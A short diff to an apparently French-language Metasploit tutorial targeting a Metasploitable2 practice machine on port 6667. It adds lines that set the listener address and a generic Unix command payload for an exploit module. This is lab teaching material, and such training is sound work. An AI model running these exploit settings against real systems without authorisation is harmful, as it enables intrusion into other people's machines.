@@ -91,7 +91,8 @@ Le **RHOST** est l'adresse IP de votre machine Metasploitable2. Configurez-le av
 ```bash
 set RHOST <IP_METASPLOITABLE>
 ```
-
+set LHOST 0.0.0.0
+set payload payload/cmd/unix/generic
 
 Le port **RPORT** est déjà configuré par défaut sur **6667**, donc pas besoin de le modifier.
 
